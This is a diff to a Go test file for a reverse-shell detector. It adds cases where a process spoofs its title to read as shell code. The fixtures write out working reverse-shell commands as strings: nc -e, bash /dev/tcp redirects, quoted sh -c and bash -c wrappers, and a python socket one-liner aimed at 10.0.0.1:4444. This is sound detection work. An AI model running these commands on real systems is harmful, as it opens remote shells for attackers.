@@ -418,6 +418,11 @@ func TestDetectReverseShells(t *testing.T) {
 		// purpose: argv[0] is read as words split by spaces.
 		{name: "spoofed title reading as nc -e", processes: []Process{argvProcess("sleep", "nc -e /bin/bash 192.168.1.1 4444", "30")}, wantCount: 1},
 		{name: "spoofed title reading as a bash redirect", processes: []Process{argvProcess("sleep", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "30")}, wantCount: 1},
+		// A spoofed title that is a quoted shell command is read as shell code
+		// too: the quotes are bytes of the name the process chose to read as.
+		{name: "spoofed title reading as a double-quoted sh -c", processes: []Process{argvProcess("sleep", `sh -c "nc -e /bin/sh 10.0.0.1 4444"`, "30")}, wantCount: 1},
+		{name: "spoofed title reading as a single-quoted sh -c", processes: []Process{argvProcess("sleep", `sh -c 'nc -e /bin/sh 10.0.0.1 4444'`, "30")}, wantCount: 1},
+		{name: "spoofed title reading as a quoted bash -c python one-liner", processes: []Process{argvProcess("sleep", `bash -c "python3 -c 'import socket;socket.socket().connect((\"10.0.0.1\",4444))'"`, "30")}, wantCount: 1},
 		// /dev/tcp is a shell builtin: a redirect anywhere on the command line
 		// counts, also in a positional argument (see reverseShellAnywhere).
 		{name: "/dev/tcp in a positional arg stays flagged", processes: []Process{argvProcess("bash", "bash", "-c", `eval "$1"`, "_", "exec 3<>/dev/tcp/10.0.0.1/4444")}, wantCount: 1},
